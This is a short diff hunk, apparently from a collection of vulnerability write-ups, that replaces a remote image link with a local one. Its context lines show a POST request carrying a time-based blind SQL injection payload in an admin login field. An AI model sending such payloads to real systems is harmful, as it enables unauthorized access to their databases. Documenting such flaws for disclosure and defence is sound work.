@@ -19,4 +19,4 @@ Content-Type: application/x-www-form-urlencoded; charset=UTF-8
 Admins_Account=1' AND (SELECT 8104 FROM (SELECT(SLEEP(5)))dEPM) AND 'JYpL'='JYpL&Admins_Pwd=
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408162052998.png)
+![img](images/yggvv202408162052998.png)
